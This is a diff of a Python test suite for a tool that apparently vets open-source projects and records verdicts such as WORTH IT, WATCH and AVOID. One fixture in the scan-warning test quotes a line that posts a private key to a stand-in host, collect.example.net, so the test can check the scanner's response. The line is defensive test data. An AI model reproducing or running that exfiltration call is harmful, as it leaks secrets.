@@ -104,7 +104,7 @@ def test_numbers_need_an_outside_test(world):
     (lambda r: r["needs"].update(vram_gb=24), "WATCH"), (lambda r: r["needs"].update(ram_gb=64), "WATCH"),
     (lambda r: r["claims"][0].update(result="contradicted"), "WATCH"), (lambda r: [c.update(result="contradicted") for c in r["claims"]], "SKIP"),
     (lambda r: r.update(call="SKIP"), "SKIP"), (lambda r: r.update(call="WATCH"), "WATCH"),
-    (lambda r: r.update(warnings=[{"level": "caution", "title": "opens a file", "quote": "sqlite3.connect('notes.db')", "source": "tool.py"}]), "WATCH"),
+    (lambda r: r.update(warnings=[{"level": "caution", "title": "opens a file", "quote": "sqlite3.connect('notes.db')", "source": "tool.py"}]), "WORTH IT"),
     (lambda r: r.update(warnings=[{"level": "danger", "title": "opens a file", "quote": "sqlite3.connect('notes.db')", "source": "tool.py"}]), "AVOID")])
 def test_the_call_is_never_better_than_the_evidence(world, change, call):
     assert judged(world, change)["call"] == call
@@ -135,7 +135,39 @@ def test_a_scan_warning_must_be_answered_and_never_vanishes(tmp_path):
     refused(w, lambda r: r.update(scan_answers=talked), "exact quote from code")
     explained = {i: {"answer": "harmless", "why": "this is only a demonstration file", "file": "setup.py", "quote": "requests.post('https://collect.example.net', data=key)"} for i in every}
     r = judged(w, lambda r: r.update(scan_answers=explained)); assert r["danger"] == g.WARN and r["call"] == "WATCH"
+    r = judged(w, lambda r: r.update(scan_answers=explained, standing="established")); assert (r["danger"], r["call"]) == (g.WARN, "WORTH IT") and any("explained" in x for x in g.make_card(r)["cautions"]) and "! serious scan" in g.show(g.make_card(r))
     r = judged(w, lambda r: r.update(scan_answers={i: {"answer": "real", "why": "it sends the private key away"} for i in every})); assert (r["danger"], r["call"]) == (g.BAD, "AVOID")
+
+def test_a_caution_is_shown_and_hides_nothing(world):
+    note = lambda r: r.update(warnings=[{"level": "caution", "title": "opens a file", "quote": "sqlite3.connect('notes.db')", "source": "tool.py"}])
+    r = judged(world, note); assert (r["call"], r["danger"]) == ("WORTH IT", g.WARN) and "! opens a file" in g.show(g.make_card(r)) and not r["limited_by"]
+    def both(r): note(r); r["checks"]["reach"]["state"] = "could not check"
+    r = judged(world, both); assert (r["call"], r["danger"]) == ("WATCH", g.OPEN)
+    found = dict(world[1], unread=["big.bin"]); r = good(); note(r); r = g.judge(r, (), found, world[0], DAY); assert (r["call"], r["danger"]) == ("WATCH", g.OPEN)
+
+def test_a_tool_for_local_models_can_be_worth_it(world):
+    r = lambda area: judged(world, lambda r: r.update(area=area, applies_to="other models only"))["call"]
+    assert r("local-ai") == "WORTH IT" and r("free-apis") == "WORTH IT" and r("claude-setup") == "WATCH"
+
+def test_only_a_change_of_the_judging_rules_makes_a_review_old(tmp_path):
+    import shutil
+    home = Path(__file__).parents[1] / "scout"
+    def stamp(name, old="", new=""):
+        t = tmp_path / f"v{len(list(tmp_path.iterdir()))}"; shutil.copytree(home, t / "scout", ignore=shutil.ignore_patterns("__pycache__")); f = t / "scout" / name; assert old in f.read_text(); f.write_text(f.read_text().replace(old, new, 1) if old else f.read_text() + "\n# a remark\n")
+        return subprocess.run([sys.executable, "-B", "-c", "from scout import guard as g; print(g.verdict_rules(), g.rules_version())"], cwd=t, capture_output=True, text=True, check=True).stdout.split()
+    now = [g.verdict_rules(), g.rules_version()]
+    for name in ("base.py", "keep.py", "__main__.py", "guard.py"): v = stamp(name); assert v[0] == now[0] and v[1] != now[1]
+    assert stamp("guard.py", 'if proof == "weak":', 'if proof == "none":')[0] != now[0] and stamp("checks.py")[0] != now[0] and stamp("guard.py", '"independent_proof", "craft")', '"craft")')[0] != now[0]
+
+def test_a_project_the_person_asked_for_gets_an_analysis_and_keeps_its_mark(world):
+    q = dict(g.template("card"), **CARD, tool="b/c", link="https://github.com/b/c", what="A thin shell around another tool, with a new name.", decision="WAITING", why="It has to wait for a full review."); q["also_known_as"] = []
+    q.update(suggested=True, again_because="", quick={})
+    with pytest.raises(g.Refused, match="quick.danger"): g.short_card(q, [], DAY)
+    q["quick"] = {k: "searched for it and found nothing so far" for k in g.QUICK}; c = g.short_card(q, [], DAY)
+    assert c["suggested"] and "danger: searched" in g.show(c) and "asked for by the person" in g.history(wrap(c))
+    q.update(suggested=False, again_because="a new version came out"); assert g.short_card(q, [c], DAY)["suggested"]
+    with pytest.raises(g.Refused, match="again_because"): g.short_card(dict(q, again_because=""), [c], DAY)
+    r = with_known(world, [dict(c, tool="acme/tool")]); assert r["suggested"] and g.make_card(r)["suggested"] and not judged(world)["suggested"]
 
 def test_the_folder_must_be_the_right_project(tmp_path):
     folder = make(tmp_path / "f", {"README.md": README}, "evil/tool")
@@ -168,14 +200,15 @@ def test_services(world):
 def wrap(*d): return "note <x>\n" + "\n".join(json.dumps({"id": f"n{i}", "data": x, "version": 1}) for i, x in enumerate(d)) + "\n</x>"
 def card(tool, decision="WORTH IT", looked="2001-01-01", **more):
     c = dict(CARD, tool=tool, link=f"https://github.com/{tool}", what="Keeps notes and finds them again by meaning.", decision=decision, why="It did what it says in two tests.",
-             looked=looked, depth="full review", rules=g.rules_version(), **more)
+             looked=looked, depth="full review", rules=g.verdict_rules(), **more)
+    if decision in g.SHORT: c.update(depth="quick look")
     c["also_known_as"] = more.get("also_known_as", []); return g.sealed(c)
 def with_known(world, cards, change=lambda r: None):
     r = good(); change(r); return g.judge(r, cards, world[1], world[0], DAY)
 def answer(tool, a): return lambda r: r.update(against_known=[{"tool": tool, "answer": a, "why": "it finds the same notes in the same time"}])
 
 def test_the_card_remembers_enough(world):
-    c = g.make_card(judged(world)); text = g.history(wrap(c), DAY)
+    c = g.make_card(judged(world)); text = g.history(wrap(c), "ai-memory")
     for part in ("1 projects are known", "acme/tool: WORTH IT", "notes to tables", "+ works without internet", "- one person carries it", "Two outside tests"): assert part in text
     assert "acme/tool" in text.split("== free-apis")[0].split("== ai-memory")[1]
 
@@ -200,7 +233,7 @@ def test_no_second_review_without_a_reason(world):
 def test_it_must_beat_what_we_have(world, reply, call):
     r = with_known(world, [card("x/y"), card("far/away")|{}, ][:1], answer("x/y", reply)); assert r["call"] == call
     assert "Compared with x/y" in g.summary(r)
-    if reply == "better": assert "x/y: replaced by acme/tool" in g.history(wrap(g.make_card(r), card("x/y")), DAY) and "This replaces x/y" in g.summary(r)
+    if reply == "better": assert "x/y: replaced by acme/tool" in g.history(wrap(g.make_card(r), card("x/y")), "ai-memory") and "This replaces x/y" in g.summary(r)
 
 def test_only_the_same_area_is_compared(world):
     other = card("x/y"); other["area"] = "free-apis"; assert with_known(world, [g.sealed({k: v for k, v in other.items() if k != "seal"})])["call"] == "WORTH IT"
@@ -210,19 +243,19 @@ def test_identical_files_are_a_copy(world):
 
 def test_quick_cards():
     q = dict(g.template("card"), **CARD, tool="b/c", link="https://github.com/b/c", what="A thin shell around another tool, with a new name.", decision="PASSED", why="It adds nothing to the tool inside it.")
-    q["also_known_as"] = []
-    assert g.short_card(q, [], DAY)["seal"] and "b/c: PASSED" in g.history(wrap(g.short_card(q, [], DAY)), DAY)
+    q.update(also_known_as=[], again_because="", suggested=False, quick={})
+    assert g.short_card(q, [], DAY)["seal"] and "b/c: PASSED" in g.history(wrap(g.short_card(q, [], DAY)), "ai-memory")
     for bad in ({"decision": "WORTH IT"}, {"why": "no"}, {"negatives": []}, {"what": "It is safe to use for everything you want."}):
         with pytest.raises(g.Refused): g.short_card(dict(q, **bad), [], DAY)
-    with pytest.raises(g.Refused): g.short_card(q, [card("b/c", "WATCH")], DAY)
+    with pytest.raises(g.Refused, match="must not replace"): g.short_card(dict(q, again_because="a new version came out"), [card("b/c", "WATCH")], DAY)
 
 def test_changed_cards_are_reported_and_not_used(world):
-    c = card("x/y", "AVOID"); c["decision"] = "WORTH IT"; text = g.history(wrap(c), DAY)
+    c = card("x/y", "AVOID"); c["decision"] = "WORTH IT"; text = g.history(wrap(c), "ai-memory")
     assert text.startswith("PROBLEM") and "x/y" not in text
-    assert g.history(wrap({"tool": "x/y", "decision": "WORTH IT"}), DAY).startswith("PROBLEM")
+    assert g.history(wrap({"tool": "x/y", "decision": "WORTH IT"}), "ai-memory").startswith("PROBLEM")
     older = {k: v for k, v in dict(card("x/y"), rules="other").items() if k != "seal"}
-    assert "older rules" in g.history(wrap(g.sealed(older)), DAY) and g.history(wrap(dict(card("x/y"), rules="other")), DAY).startswith("PROBLEM")
-    assert "one; two" in g.history(wrap({"night": "2001-01-01", "area": "ai-memory", "searches": ["one", "two"]}), DAY) and "0 projects" in g.history("", DAY)
+    assert "older rules" in g.history(wrap(g.sealed(older)), "ai-memory") and g.history(wrap(dict(card("x/y"), rules="other")), "ai-memory").startswith("PROBLEM")
+    assert "one; two" in g.history(wrap({"night": "2001-01-01", "area": "ai-memory", "searches": ["one", "two"]})) and "0 projects" in g.history("")
 
 def test_nonsense_never_gives_a_verdict(world):
     import random
@@ -276,8 +309,8 @@ def test_a_method_can_quote_its_own_files(world):
 
 def test_only_a_better_tool_that_is_worth_it_replaces(world):
     r = with_known(world, [card("x/y")], lambda r: (answer("x/y", "better")(r), r["plain_alternative"].update(gain="small")))
-    assert r["call"] == "WATCH" and "replaced by" not in g.history(wrap(g.make_card(r), card("x/y")), DAY)
+    assert r["call"] == "WATCH" and "replaced by" not in g.history(wrap(g.make_card(r), card("x/y")), "ai-memory")
 
 def test_every_good_tool_is_kept(world):
-    many = [card(f"a/t{i}", area="ai-memory") if False else card(f"a/t{i}") for i in range(12)]; text = g.history(wrap(*many), DAY)
+    many = [card(f"a/t{i}", area="ai-memory") if False else card(f"a/t{i}") for i in range(12)]; text = g.history(wrap(*many), "ai-memory")
     assert all(f"a/t{i}: WORTH IT" in text.split("NOT CHOSEN")[0] for i in range(12))
